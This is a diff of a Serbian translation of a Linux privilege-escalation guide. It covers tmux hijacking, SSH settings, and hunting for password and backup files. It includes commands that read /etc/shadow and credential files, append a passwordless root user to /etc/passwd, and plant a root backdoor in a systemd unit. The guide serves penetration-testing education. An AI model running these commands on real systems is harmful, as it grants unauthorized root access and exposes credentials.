+**Прикажи tmux сесије**
 
 ```bash
 tmux ls
@@ -1943,9 +1945,9 @@ ps aux | grep tmux #Search for tmux consoles not using default folder for socket
 tmux -S /tmp/dev_sess ls #List using that socket, you can start a tmux session in that socket with: tmux -S /tmp/dev_sess
 ```
 
-![Lokacije socket-a (neki sistemi izlažu jedan kao simboličku vezu ka drugom) - tmux sessions hijacking: tmux -S /tmp/dev sess ls Izlistajte sesije koristeći taj socket; možete pokrenuti tmux sesiju na tom socket-u...](<../../images/image (837).png>)
+![Локације сокета (неки системи једну приказују као симболичку везу ка другој) — отимање tmux сесија: tmux -S /tmp/dev sess ls Приказ помоћу тог сокета; можете покренути tmux сесију на том сокету...](<../../images/image (837).png>)
 
-**Povežite se sa sesijom**
+**Прикачи се на сесију**
 
 ```bash
 tmux attach -t myname #If you write something in this session it will appears in the other opened one
@@ -1957,58 +1959,58 @@ rw-rw---- 1 root devs 0 Sep  1 06:27 /tmp/dev_sess #In this case root and devs c
 tmux -S /tmp/dev_sess attach -t 0 #Attach using a non-default tmux socket
 ```
 
-Proverite **Valentine box from HTB** za primer.
+Погледајте **HTB машину Valentine** као пример.
 
 ## SSH
 
-### Predvidljiv PRNG u Debian OpenSSL-u - CVE-2008-0166
+### <span class="translation-source-anchor" id="debian-openssl-predictable-prng---cve-2008-0166"></span>Предвидљив PRNG у Debian OpenSSL-у — CVE-2008-0166
 
-Ključevi generisani pomoću pogođenih Debian ili derivativnih OpenSSL verzija tokom istorijskog perioda ranjivosti mogu imati predvidljivu nasumičnost; trenutna distribucija na hostu ili zakrpljena verzija OpenSSL-a ne govore kako je stariji ključ generisan. Proverite **konkretan ključ** pomoću odgovarajuće istorijske blacklist liste i utvrdite njegovo poreklo. Debianov priručnik [`ssh-vulnkey`](https://manpages.debian.org/wheezy/openssh-client/ssh-vulnkey.1.en.html) opisuje proveru javnih ključeva i datoteka `authorized_keys`, a [DSA-1571-1](https://security-tracker.debian.org/tracker/DSA-1571-1) beleži ispravku za OpenSSL. Zapis u datoteci `authorized_keys` privilegovanog naloga predstavlja trag za eskalaciju samo ako se može doći do odgovarajućeg privatnog ključa i ako efektivna SSH politika i dalje prihvata taj ključ za taj nalog; slab **host** ključ sam po sebi nije akreditiv za prijavu. Zamenite kompromitovane ključeve i uklonite njihova stara ovlašćenja.
+Кључеви генерисани помоћу погођених Debian или изведених OpenSSL верзија током историјског периода рањивости можда имају предвидљиву случајност; тренутна дистрибуција на хосту или закрпљена верзија OpenSSL-а не утврђују како је генерисан старији кључ. Проверите **конкретан кључ** у односу на одговарајућу историјску црну листу и његово порекло. У [Debian-овом приручнику `ssh-vulnkey`](https://manpages.debian.org/wheezy/openssh-client/ssh-vulnkey.1.en.html) описана је провера јавних кључева и датотеке `authorized_keys`, а у [DSA-1571-1](https://security-tracker.debian.org/tracker/DSA-1571-1) забележена је исправка за OpenSSL. Ставка у датотеци `authorized_keys` привилегованог налога указује на могућност ескалације само ако је одговарајући приватни кључ могуће повратити и ако важећа SSH политика и даље прихвата тај кључ за тај налог; слаб **кључ хоста** сам по себи није акредитив за пријаву. Замените компромитоване кључеве и уклоните стара овлашћења за њих.
 
-### Zanimljive vrednosti SSH konfiguracije
+### <span class="translation-source-anchor" id="ssh-interesting-configuration-values"></span>Занимљиве вредности SSH конфигурације
 
-- **PasswordAuthentication:** Određuje da li je dozvoljena autentifikacija lozinkom. Podrazumevana vrednost u upstream OpenSSH-u je `yes`; konfiguracija distribucije može da je nadjača.
-- **PubkeyAuthentication:** Određuje da li je dozvoljena autentifikacija javnim ključem. Podrazumevana vrednost je `yes`.
-- **PermitEmptyPasswords**: Kada je dozvoljena autentifikacija lozinkom, određuje da li server dozvoljava prijavu na naloge sa praznim lozinkama. Podrazumevana vrednost je `no`.
+- **PasswordAuthentication:** Одређује да ли је дозвољена аутентификација лозинком. Подразумевана вредност у изворном OpenSSH-у је `yes`; конфигурација дистрибуције може је заменити.
+- **PubkeyAuthentication:** Одређује да ли је дозвољена аутентификација јавним кључем. Подразумевана вредност је `yes`.
+- **PermitEmptyPasswords**: Када је дозвољена аутентификација лозинком, одређује да ли сервер дозвољава пријаву налозима са празним низом лозинке. Подразумевана вредност је `no`.
 
-### Datoteke za kontrolu prijave
+### <span class="translation-source-anchor" id="login-control-files"></span>Датотеке за контролу пријављивања
 
-Ove datoteke utiču na to ko može da se prijavi i kako:
+Ове датотеке утичу на то ко може да се пријави и на који начин:
 
-- **`/etc/nologin`**: ako postoji, blokira prijave korisnika koji nisu root i prikazuje svoju poruku.
-- **`/etc/securetty`**: ograničava gde root može da se prijavi (dozvoljena TTY lista).
-- **`/etc/motd`**: baner nakon prijave (može da leak-uje informacije o okruženju ili održavanju).
+- **`/etc/nologin`**: ако постоји, блокира пријављивање корисника који нису root и приказује њену поруку.
+- **`/etc/securetty`**: ograničava gde root može da se prijavi (dozvoljene TTY sesije).
+- **`/etc/motd`**: poruka nakon prijave (može da otkrije detalje o okruženju ili održavanju).
 
 ### PermitRootLogin
 
-Određuje da li root može da se prijavi pomoću ssh-a. Podrazumevana vrednost u upstream OpenSSH-u je `prohibit-password`; konfiguracija distribucije može da je nadjača. Moguće vrednosti:
+Određuje da li root može da se prijavi pomoću ssh-a. Podrazumevana vrednost u upstream verziji OpenSSH-a je `prohibit-password`; konfiguracija distribucije može da je nadjača. Moguće vrednosti:
 
 - `yes`: root može da se prijavi pomoću lozinke i privatnog ključa
 - `without-password` ili `prohibit-password`: root može da se prijavi samo pomoću privatnog ključa
-- `forced-commands-only`: root može da se prijavi samo pomoću privatnog ključa i ako su navedene opcije za komande
-- `no` : ne
+- `forced-commands-only`: root može da se prijavi samo pomoću privatnog ključa i ako su navedene opcije komandi
+- `no` : no
 
-### Pouzdani autoriteti za SSH korisničke sertifikate
+### <span class="translation-source-anchor" id="trusted-ssh-user-certificate-authorities"></span>Pouzdani izdavaoci SSH korisničkih sertifikata
 
-`TrustedUserCAKeys` navodi javne ključeve kojima sshd veruje za potpisivanje **korisničkih** sertifikata. Ako je odgovarajući privatni CA ključ čitljiv korisniku sa nižim privilegijama, proverite ko može da dobije sertifikat i kao koje naloge može da se autentifikuje. `AuthorizedPrincipalsFile` ili `AuthorizedPrincipalsCommand` mogu da ograniče prihvaćena imena; ako nijedno nije konfigurisano, sertifikat mora da sadrži ime ciljnog naloga. `PermitRootLogin prohibit-password` blokira prijavu root-a lozinkom, ali i dalje može da dozvoli autentifikaciju sertifikatom. Sama izložena putanja do ključa ne dokazuje da je pristup moguć: proverite par javnog i privatnog ključa, efektivna `Match` pravila, politiku naloga, lozinku ključa, opoziv i prihvaćene algoritme potpisa. Ne uključujte bajtove privatnog ključa u izlaz enumeracije. Pogledajte [priručnik za konfiguraciju OpenSSH servera](https://man.openbsd.org/sshd_config#TrustedUserCAKeys).
+`TrustedUserCAKeys` navodi javne ključeve za koje sshd veruje da potpisuju sertifikate **korisnika** . Ako je odgovarajući privatni CA ključ čitljiv korisniku sa nižim privilegijama, proverite ko može da pribavi sertifikat i kao koje naloge bi mogao da se autentifikuje. `AuthorizedPrincipalsFile` ili `AuthorizedPrincipalsCommand` mogu da ograniče prihvaćena imena; ako nijedno nije konfigurisano, sertifikat mora da sadrži ime ciljnog naloga. `PermitRootLogin prohibit-password` blokira autentifikaciju root-a lozinkom, ali i dalje može da dozvoli autentifikaciju sertifikatom. Sama izložena putanja do ključa ne dokazuje da je pristup moguć: proverite par javnog i privatnog ključa, efektivna pravila `Match`, pravila naloga, lozinku za ključ, opoziv i prihvaćene algoritme potpisa. Ne uključujte bajtove privatnog ključa u izlaz enumeracije. Pogledajte [priručnik za konfiguraciju OpenSSH servera](https://man.openbsd.org/sshd_config#TrustedUserCAKeys).
 
-Privatni CA ključ može da se koristi i **bez mogućnosti čitanja** od strane trenutnog korisnika ako pravilo za delegiranje privilegija dozvoljava tom korisniku da, u identitetu vlasnika ključa, pozove neograničen [potpisivač sertifikata kao što je `ssh-keygen -s`](https://man.openbsd.org/ssh-keygen#-s). Uporedite tačnu dozvoljenu komandu i argumente sa pristupom potpisivačkog naloga ključu, javnim CA ključem kojem veruje efektivna sshd konfiguracija, principal-om prihvaćenim za ciljni nalog, važenjem sertifikata i politikom prijave tog naloga. Delegirana komanda za potpisivanje ili pouzdana CA datoteka same po sebi ne dokazuju pristup drugom nalogu; nemojte potpisivati probni sertifikat tokom pasivne enumeracije.
+Privatni CA ključ može biti upotrebljiv i **ako nije čitljiv** trenutnom korisniku, ukoliko pravilo delegiranja privilegija dozvoljava tom korisniku da pod identitetom vlasnika ključa pozove neograničeni [potpisivač sertifikata kao što je `ssh-keygen -s`](https://man.openbsd.org/ssh-keygen#-s). Uporedite tačnu dozvoljenu komandu i argumente sa pristupom naloga potpisivača ključu, javnim CA-om kojem veruje efektivna konfiguracija sshd-a, principalom prihvaćenim za ciljni nalog, važenjem sertifikata i pravilima prijavljivanja za taj nalog. Delegirana komanda za potpisivanje ili sama pouzdana CA datoteka ne dokazuju pristup drugom nalogu; nemojte potpisivati probni sertifikat tokom pasivne enumeracije.
 
-Za zasebnu putanju poverenja CA za pojedinačni nalog pogledajte [zabunu oko delimitera principal-a u SSH sertifikatima](../../../network-services-pentesting/pentesting-ssh.md#ssh-certificate-principal-delimiter-confusion).
+Za zasebnu putanju poverenja ka CA-u po nalogu pogledajte [zabunu oko separatora principala SSH sertifikata](../../../network-services-pentesting/pentesting-ssh.md#ssh-certificate-principal-delimiter-confusion).
 
 ### AuthorizedKeysFile
 
-Navodi datoteke koje sadrže javne ključeve za autentifikaciju korisnika. Može da sadrži tokene kao što je `%h`, koji će biti zamenjeni putanjom do matičnog direktorijuma. **Možete navesti apsolutne putanje** (koje počinju sa `/`) ili **relativne putanje u odnosu na korisnikov matični direktorijum**. Na primer:
+Određuje datoteke koje sadrže javne ključeve koji mogu da se koriste za autentifikaciju korisnika. Može da sadrži tokene kao što je `%h`, koji će biti zamenjeni kućnim direktorijumom. **Možete da navedete apsolutne putanje** (koje počinju sa `/`) ili **relativne putanje od korisnikovog kućnog direktorijuma**. Na primer:
 
 ```bash
 AuthorizedKeysFile    .ssh/authorized_keys access
 ```
 
-Ta konfiguracija označava da će, ako pokušate da se prijavite pomoću **privatnog** ključa korisnika "**testusername**", ssh uporediti javni ključ vašeg ključa sa ključevima koji se nalaze u `/home/testusername/.ssh/authorized_keys` i `/home/testusername/access`
+Ta konfiguracija znači da će ssh, ako pokušate da se prijavite pomoću **privatnog** ključa korisnika „**testusername**“, uporediti javni ključ vašeg ključa sa onima koji se nalaze u `/home/testusername/.ssh/authorized_keys` i `/home/testusername/access`
 
 ### ForwardAgent/AllowAgentForwarding
 
-SSH agent forwarding vam omogućava da **koristite svoje lokalne SSH ključeve umesto da ključeve** (bez passphrase-a!) ostavljate na serveru. Tako ćete moći da **jump** putem ssh-a **na host**, a zatim odatle **jump na drugi host** **pomoću** **ključa** koji se nalazi na vašem **početnom hostu**.
+Prosleđivanje SSH agenta omogućava vam da **koristite lokalne SSH ključeve umesto da ostavljate ključeve** (bez lozinki!) na serveru. Tako ćete moći da **pređete** preko ssh-a **na jedan host** , a zatim odatle da **pređete na drugi** host **pomoću** **ključa** koji se nalazi na vašem **početnom hostu**.
 
 Ovu opciju treba da podesite u `$HOME/.ssh.config` ovako:
 
@@ -2017,33 +2019,33 @@ Host example.com
   ForwardAgent yes
 ```
 
-Obratite pažnju na to da će, ako je `Host` svaki put podešen na `*`, host moći da pristupi ključevima svaki put kada korisnik pređe na drugu mašinu (što predstavlja bezbednosni problem).
+Imajte na umu da će, ako je `Host` podešen na `*` svaki put kada korisnik pređe na drugu mašinu, taj host moći da pristupi ključevima (što predstavlja bezbednosni problem).
 
-Datoteka `/etc/ssh_config` može **da nadjača** ove **opcije** i da dozvoli ili zabrani ovu konfiguraciju.\
+Datoteka `/etc/ssh_config` može da **nadjača** ove **opcije** i da dozvoli ili zabrani ovu konfiguraciju.\
 Datoteka `/etc/sshd_config` može da **dozvoli** ili **zabrani** prosleđivanje ssh-agent-a pomoću ključne reči `AllowAgentForwarding` (podrazumevano je dozvoljeno).
 
-Ako utvrdite da je prosleđivanje agent-a konfigurisano u okruženju, pročitajte sledeću stranicu jer **možda možete to da zloupotrebite za eskalaciju privilegija**:
+Ako primetite da je prosleđivanje agenta podešeno u nekom okruženju, pročitajte sledeću stranicu jer **možda možete da ga zloupotrebite za eskalaciju privilegija**:
 
 
 {{#ref}}
 ../../user-information/ssh-forward-agent-exploitation.md
 {{#endref}}
 
-## Zanimljive datoteke
+## <span class="translation-source-anchor" id="interesting-files"></span>Zanimljive datoteke
 
-### Datoteke profila
+### <span class="translation-source-anchor" id="profiles-files"></span>Datoteke profila
 
-Datoteka `/etc/profile` i datoteke u direktorijumu `/etc/profile.d/` su **skripte koje se izvršavaju kada korisnik pokrene novu ljusku**. Zato, ako možete da **pišete u bilo koju od njih ili da je izmenite, možete da eskalirate privilegije**.
+Datoteka `/etc/profile` i datoteke u direktorijumu `/etc/profile.d/` predstavljaju **skripte koje se izvršavaju kada korisnik pokrene novu ljusku**. Zato, ako možete da **pišete u neku od njih ili da je izmenite, možete da eskalirate privilegije**.
 
 ```bash
 ls -l /etc/profile /etc/profile.d/
 ```
 
-Ako pronađeš neku neobičnu profile skriptu, proveri da li sadrži **osetljive podatke**.
+Ako pronađete neku neobičnu skriptu profila, trebalo bi da proverite da li sadrži **osetljive podatke**.
 
-### Passwd/Shadow datoteke
+### <span class="translation-source-anchor" id="passwdshadow-files"></span>Datoteke passwd/shadow
 
-U zavisnosti od OS-a, datoteke `/etc/passwd` i `/etc/shadow` možda imaju drugačija imena ili postoji njihova rezervna kopija. Zato se preporučuje da **pronađeš sve te datoteke** i **proveriš da li možeš da ih čitaš**, kako bi utvrdio **da li sadrže hash-eve**:
+U zavisnosti od operativnog sistema, datoteke `/etc/passwd` i `/etc/shadow` mogu imati drugačije nazive ili mogu postojati njihove rezervne kopije. Zato se preporučuje da **pronađete sve** i **proverite da li možete da ih čitate** kako biste utvrdili **da li se u njima nalaze heševi** :
 
 ```bash
 #Passwd equivalent files
@@ -2052,15 +2054,15 @@ cat /etc/passwd /etc/pwd.db /etc/master.passwd /etc/group 2>/dev/null
 cat /etc/shadow /etc/shadow- /etc/shadow~ /etc/gshadow /etc/gshadow- /etc/master.passwd /etc/spwd.db /etc/security/opasswd 2>/dev/null
 ```
 
-U nekim slučajevima možete pronaći **hash-eve lozinki** u datoteci `/etc/passwd` (ili ekvivalentnoj)
+Ponekad se u datoteci `/etc/passwd` (ili ekvivalentnoj) mogu pronaći **heševi lozinki** .
 
 ```bash
 grep -v '^[^:]*:[x\*]' /etc/passwd /etc/pwd.db /etc/master.passwd /etc/group 2>/dev/null
 ```
 
-### Upisiv /etc/passwd
+### <span class="translation-source-anchor" id="writable-etcpasswd"></span>Datoteka /etc/passwd sa dozvolom upisa
 
-Prvo, generišite lozinku jednom od sledećih komandi.
+Najpre generišite lozinku pomoću jedne od sledećih komandi.
 
 ```
 openssl passwd -1 -salt hacker hacker
@@ -2068,34 +2070,34 @@ mkpasswd -m SHA-512 hacker
 python2 -c 'import crypt; print crypt.crypt("hacker", "$6$salt")'
 ```
 
-Zatim dodajte korisnika `hacker` i generisanu lozinku.
+Zatim dodajte korisnika `hacker` i postavite generisanu lozinku.
 
 ```
 hacker:GENERATED_PASSWORD_HERE:0:0:Hacker:/root:/bin/bash
 ```
 
-Npr: `hacker:$1$hacker$TzyKlv0/R/c28R.GAeLw.1:0:0:Hacker:/root:/bin/bash`
+Npr.: `hacker:$1$hacker$TzyKlv0/R/c28R.GAeLw.1:0:0:Hacker:/root:/bin/bash`
 
 Sada možete da koristite komandu `su` sa `hacker:hacker`
 
-Druga mogućnost je da upotrebite sledeće linije da biste dodali probnog korisnika bez lozinke.\
-UPOZORENJE: možete da narušite trenutnu bezbednost mašine.
+Umesto toga, možete da upotrebite sledeće redove da biste dodali probnog korisnika bez lozinke.\
+UPOZORENJE: time možete da narušite postojeću bezbednost mašine.
 
 ```
 echo 'dummy::0:0::/root:/bin/bash' >>/etc/passwd
 su - dummy
 ```
 
-NAPOMENA: Na BSD platformama, `/etc/passwd` se nalazi u datotekama `/etc/pwd.db` i `/etc/master.passwd`, a `/etc/shadow` je preimenovan u `/etc/spwd.db`.
+NAPOMENA: Na BSD platformama, `/etc/passwd` se nalazi u datotekama `/etc/pwd.db` i `/etc/master.passwd`, a `/etc/shadow` je preimenovana u `/etc/spwd.db`.
 
-Trebalo bi da proverite da li možete da **pišete u neke osetljive datoteke**. Na primer, možete li da pišete u neku **datoteku konfiguracije servisa**?
+Trebalo bi da proverite da li možete da **pišete u neke osetljive datoteke**. Na primer, možete li da pišete u neku **datoteku konfiguracije usluge**?
 
 ```bash
 find / '(' -type f -or -type d ')' '(' '(' -user $USER ')' -or '(' -perm -o=w ')' ')' 2>/dev/null | grep -v '/proc/' | grep -v $HOME | sort | uniq #Find files owned by the user or writable by anybody
 for g in `groups`; do find \( -type f -or -type d \) -group $g -perm -g=w 2>/dev/null | grep -v '/proc/' | grep -v $HOME; done #Find files writable by any group of the user
 ```
 
-Na primer, ako mašina pokreće **tomcat** server i možete da **izmenite konfiguracionu datoteku Tomcat servisa unutar /etc/systemd/,** onda možete da izmenite linije:
+Na primer, ako mašina pokreće server **tomcat** i možete da **izmenite Tomcat-ovu konfiguracionu datoteku usluge u direktorijumu /etc/systemd/,** možete da izmenite redove:
 
 ```
 ExecStart=/path/to/backdoor
@@ -2103,17 +2105,17 @@ User=root
 Group=root
 ```
 
-Vaš backdoor će biti izvršen kada sledeći put pokrenu tomcat.
+Vaša zadnja vrata biće izvršena sledeći put kada se tomcat pokrene.
 
-### Proverite fascikle
+### <span class="translation-source-anchor" id="check-folders"></span>Proverite direktorijume
 
-Sledeće fascikle mogu sadržati rezervne kopije ili zanimljive informacije: **/tmp**, **/var/tmp**, **/var/backups, /var/mail, /var/spool/mail, /etc/exports, /root** (Verovatno nećete moći da pročitate poslednju, ali pokušajte)
+Sledeći direktorijumi mogu da sadrže rezervne kopije ili zanimljive podatke: **/tmp**, **/var/tmp**, **/var/backups, /var/mail, /var/spool/mail, /etc/exports, /root** (Verovatno nećete moći da pročitate poslednji, ali pokušajte)
 
 ```bash
 ls -a /tmp /var/tmp /var/backups /var/mail/ /var/spool/mail/ /root
 ```
 
-### Neobične lokacije/fajlovi u vlasništvu
+### <span class="translation-source-anchor" id="weird-locationowned-files"></span>Neobične lokacije/datoteke u vašem vlasništvu
 
 ```bash
 #root owned files in /home folders
@@ -2132,42 +2134,42 @@ for g in `groups`;
 done
 ```
 
-### Izmenjene datoteke u poslednjih nekoliko minuta
+### <span class="translation-source-anchor" id="modified-files-in-last-mins"></span>Izmenjene datoteke u poslednjih min minuta
 
 ```bash
 find / -type f -mmin -5 ! -path "/proc/*" ! -path "/sys/*" ! -path "/run/*" ! -path "/dev/*" ! -path "/var/lib/*" 2>/dev/null
 ```
 
-### Sqlite DB files
+### <span class="translation-source-anchor" id="sqlite-db-files"></span>SQLite datoteke baze podataka
 
 ```bash
 find / -name '*.db' -o -name '*.sqlite' -o -name '*.sqlite3' 2>/dev/null
 ```
 
-Za čitljive baze podataka aplikacija pregledajte nazive tabela i kolona i potražite korisnička imena i hash vrednosti lozinki. Pronalaženje hash vrednosti, otkrivanje lozinke i potvrda da se ista lozinka koristi za lokalni nalog odvojeni su koraci; generički 32-znakovni heksadecimalni niz nije dovoljan da bi se zaključilo da je u pitanju MD5 ili da postoji pristup nalogu.
+Kod čitljivih baza podataka aplikacije, pregledajte nazive tabela i kolona u potrazi za korisničkim imenima i heševima lozinki. Pronalaženje heša, vraćanje njegove lozinke i dokazivanje da se ona ponovo koristi za lokalni nalog odvojeni su koraci; generički heksadecimalni niz od 32 znaka nije dovoljan da bi se zaključilo da je reč o MD5 hešu ili da postoji pristup nalogu.
 
-### \*\_history, .sudo_as_admin_successful, profile, bashrc, httpd.conf, .plan, .htpasswd, .git-credentials, .rhosts, hosts.equiv, Dockerfile, docker-compose.yml files
+### <span class="translation-source-anchor" id="_history-sudo_as_admin_successful-profile-bashrc-httpdconf-plan-htpasswd-git-credentials-rhosts-hostsequiv-dockerfile-docker-composeyml-files"></span>\*\_history, .sudo_as_admin_successful, profile, bashrc, httpd.conf, .plan, .htpasswd, .git-credentials, .rhosts, hosts.equiv, Dockerfile, docker-compose.yml datoteke
 
 ```bash
 find / -type f \( -name "*_history" -o -name ".sudo_as_admin_successful" -o -name ".profile" -o -name "*bashrc" -o -name "httpd.conf" -o -name "*.plan" -o -name ".htpasswd" -o -name ".git-credentials" -o -name "*.rhosts" -o -name "hosts.equiv" -o -name "Dockerfile" -o -name "docker-compose.yml" \) 2>/dev/null
 ```
 
-Ako čitljiva istorija shell-a sadrži komandu `sudo` iza koje sledi kratak red koji liči na lozinku, ručno proverite okolne redove. Lozinka uneta u uobičajeni `sudo` prompt ne čuva se u istoriji shell-a; naredni red je samo mogući slučajni unos u shell, a ne dokaz da je lozinka važeća. Marker `.sudo_as_admin_successful` beleži prethodnu upotrebu, a ne trenutnu autorizaciju.
+Ako čitljiva istorija komandne ljuske sadrži komandu `sudo` iza koje sledi kratak red nalik lozinki, ručno pregledajte okolne redove. Lozinka uneta u uobičajeni upit `sudo` komande ne čuva se u istoriji komandne ljuske; naredni red može biti slučajno unet u komandnu ljusku, ali nije dokaz da je reč o važećoj lozinci. Oznaka `.sudo_as_admin_successful` beleži prethodnu upotrebu, a ne trenutno ovlašćenje.
 
-### Skriveni fajlovi
+### <span class="translation-source-anchor" id="hidden-files"></span>Skrivene datoteke
 
 ```bash
 find / -type f -iname ".*" -ls 2>/dev/null
 ```
 
-### **Skripte/binarne datoteke u PATH-u**
+### <span class="translation-source-anchor" id="scriptbinaries-in-path"></span>**Skripte/binarne datoteke u PATH-u**
 
 ```bash
 for d in `echo $PATH | tr ":" "\n"`; do find $d -name "*.sh" 2>/dev/null; done
 for d in `echo $PATH | tr ":" "\n"`; do find $d -type f -executable 2>/dev/null; done
 ```
 
-### **Veb datoteke**
+### <span class="translation-source-anchor" id="web-files"></span>**Veb datoteke**
 
 ```bash
 ls -alhR /var/www/ 2>/dev/null
@@ -2176,44 +2178,44 @@ ls -alhR /usr/local/www/apache22/data/
 ls -alhR /opt/lampp/htdocs/ 2>/dev/null
 ```
 
-### **Rezervne kopije**
+### <span class="translation-source-anchor" id="backups"></span>**Rezervne kopije**
 
-Pregledajte čitljive datoteke u direktorijumima sa rezervnim kopijama, kao i datoteke čiji **nazivi** sadrže `backup`: arhiva sa neprozirnim nazivom ili šifrovanom ekstenzijom i dalje može otkriti stare podatke aplikacije. Šifrovana arhiva samo je kandidat za proveru izloženosti. Oporavak lozinke, pregled njenog sadržaja, oporavak hash-a aplikacije i ponovna upotreba te lozinke za Unix nalog zasebni su koraci koje treba proveriti; hash u arhivi ne dokazuje da je moguć lokalni login.
+Pregledajte čitljive datoteke u direktorijumima rezervnih kopija, kao i datoteke čiji **nazivi** sadrže `backup`: arhiva nejasnog naziva ili sa nastavkom koji ukazuje na šifrovanje i dalje može otkriti stare podatke aplikacije. Šifrovana arhiva je samo potencijalno izložena datoteka. Oporavak lozinke, pregled njenog sadržaja, pronalaženje heša aplikacije i provera da li se ta lozinka koristi i za Unix nalog odvojeni su koraci koje treba proveriti; heš u arhivi ne dokazuje mogućnost lokalnog prijavljivanja.
 
-Čitljive rezervne kopije virtuelnih mašina takođe treba pregledati. VirtualBox `.vbox` konfiguracija može da otkrije prikačene `.vdi` slike i sadrži metapodatke ključa za šifrovanje diska; [VirtualBox dokumentuje da se šifrovani ključ podataka čuva u konfiguraciji VM-a](https://docs.oracle.com/en/virtualization/virtualbox/7.0/user/AdvancedTopics.html). I konfiguracija i slika moraju biti dostupne da bi bio moguć offline pregled diska. Gostujući volumen može imati zaseban [LUKS sloj šifrovanja](https://gitlab.com/cryptsetup/cryptsetup/-/blob/main/man/cryptsetup.8.adoc), za koji je potreban poseban ključ. Čak i nakon ovlašćenog dešifrovanja, stare skripte ili konfiguracije mogu sadržati lozinku; utvrdite da li je credential i dalje važeći za nalog na hostu i da li njegova efektivna `sudo` politika dozvoljava privilegovanu komandu pre nego što ovo nazovete lokalnom eskalacijom privilegija. Tokom pasivnog enumerisanja popišite putanje i dozvole bez kopiranja, dešifrovanja ili montiranja slika.
+Čitljive rezervne kopije virtuelnih mašina zaslužuju isti pregled. VirtualBox konfiguracija `.vbox` može da otkrije povezane `.vdi` slike i sadrži metapodatke o šifrovanom ključu diska; [VirtualBox dokumentuje da se šifrovani ključ podataka čuva u konfiguraciji virtuelne mašine](https://docs.oracle.com/en/virtualization/virtualbox/7.0/user/AdvancedTopics.html). Konfiguracija i slika diska moraju biti dostupne da bi bio moguć pregled diska van mreže. Sveska za gostujući sistem može imati sopstveni [LUKS sloj šifrovanja](https://gitlab.com/cryptsetup/cryptsetup/-/blob/main/man/cryptsetup.8.adoc), za koji je potreban poseban ključ. Čak i nakon ovlašćenog dešifrovanja, stare skripte ili konfiguracija mogu sadržati lozinku; pre nego što ovo nazovete lokalnom eskalacijom privilegija, utvrdite da li je akreditiv i dalje važeći za nalog na hostu i da li njegova efektivna `sudo` politika dozvoljava izvršavanje privilegovane komande. Popišite putanje i dozvole bez kopiranja, dešifrovanja ili montiranja slika tokom pasivnog pretraživanja.
 
-Prilikom pregleda čitljive arhive, prvo izlistajte nazive njenih članova, pa tek onda bilo šta raspakujte: mogu biti prisutne skrivene datoteke za autentifikaciju, materijal sa kodovima za oporavak ili SSH ključevi, čak i ako su aktivne kopije zaštićene. Nazivi datoteka samo ukazuju na mogući trag; zasebno proverite materijal i eventualnu ponovnu upotrebu naloga.
+Pri pregledanju čitljive arhive, najpre izlistajte nazive datoteka u njoj, pre nego što bilo šta raspakujete: moguće je da sadrži skrivene datoteke za autentifikaciju, materijal sa kodovima za oporavak ili SSH ključeve, čak i ako su aktivne kopije zaštićene. Nazivi datoteka samo ukazuju na trag; zasebno proverite materijal i da li se nalog koristi i na drugim mestima.
 
-Dajte prednost **čitljivim arhivama u vlasništvu drugog korisnika** u direktorijumima sa rezervnim kopijama, naročito arhivama u vlasništvu root-a i onima dostupnim preko članstva u grupi. Stara arhiva može sadržati konfiguraciju ili tajnu za autentifikaciju, čak i kada je aktivna kopija zaštićena. Za lokalni backup UI kao što je [Backrest](https://garethgeorge.github.io/backrest/), proverite efektivni nalog servisa i da li korisnik sa nižim privilegijama može da čita njegovu konfiguraciju ili da se autentifikuje na UI. Njegovi [hooks](https://garethgeorge.github.io/backrest/docs/hooks) i [restic command interface](https://github.com/garethgeorge/backrest/blob/main/proto/v1/service.proto) mogu da rade sa privilegijama servisa za pristup datotekama i izvršavanje komandi; listener vezan samo za loopback sam po sebi ne određuje uticaj. Backrest `passwordBcrypt` je bcrypt hash kodiran u base64 formatu u njegovom [authentication code-u](https://github.com/garethgeorge/backrest/blob/main/internal/auth/auth.go), a ne lozinka u čistom tekstu. Proverite identitet servisa, upotrebljive credentials i pristup relevantnom planu ili repozitorijumu pre nego što izloženu arhivu ili UI označite kao granicu privilegija.
+Dajte prednost **čitljivim arhivama u vlasništvu drugog korisnika** u direktorijumima rezervnih kopija, posebno arhivama čiji je vlasnik root i onima kojima se može pristupiti članstvom u grupi. Stara arhiva može sadržati konfiguraciju ili tajnu za autentifikaciju, čak i kada je aktivna kopija zaštićena. Kod lokalnog korisničkog interfejsa za rezervne kopije, kao što je [Backrest](https://garethgeorge.github.io/backrest/), proverite efektivni nalog servisa i da li korisnik sa nižim privilegijama može da čita njegovu konfiguraciju ili da se autentifikuje u interfejsu. Njegove [kuke](https://garethgeorge.github.io/backrest/docs/hooks) i [interfejs za restic komande](https://github.com/garethgeorge/backrest/blob/main/proto/v1/service.proto) mogu da rade sa dozvolama demona za pristup datotekama i izvršavanje komandi; sam slušalac na povratnoj petlji ne određuje uticaj. `passwordBcrypt` у Backrest-у је bcrypt хеш кодиран у base64 формату у његовом [коду за аутентификацију](https://github.com/garethgeorge/backrest/blob/main/internal/auth/auth.go), а не лозинка у отвореном тексту. Пре него што изложену архиву или кориснички интерфејс сматрате границом привилегија, потврдите идентитет сервиса, важеће акредитиве и приступ релевантном плану или репозиторијуму.
 
 ```bash
 find /var /etc /bin /sbin /home /usr/local/bin /usr/local/sbin /usr/bin /usr/games /usr/sbin /root /tmp -type f \( -name "*backup*" -o -name "*\.bak" -o -name "*\.bck" -o -name "*\.bk" \) 2>/dev/null
 ```
 
-### Poznate datoteke koje sadrže lozinke
+### <span class="translation-source-anchor" id="known-files-containing-passwords"></span>Познате датотеке које садрже лозинке
 
-Pročitajte kod alata [**linPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/linPEAS); on traži **nekoliko mogućih datoteka koje mogu da sadrže lozinke**.\
-**Još jedan zanimljiv alat** koji možete da koristite za to je: [**LaZagne**](https://github.com/AlessandroZ/LaZagne), aplikacija otvorenog koda koja se koristi za preuzimanje velikog broja lozinki sačuvanih na lokalnom računaru za Windows, Linux i Mac.
+Прочитајте код алатке [**linPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/linPEAS); она претражује **неколико могућих датотека које могу да садрже лозинке**.\
+**Још једна занимљива алатка** коју можете користити за то је [**LaZagne**](https://github.com/AlessandroZ/LaZagne), апликација отвореног кода која служи за преузимање великог броја лозинки сачуваних на локалном рачунару са системом Windows, Linux или Mac.
 
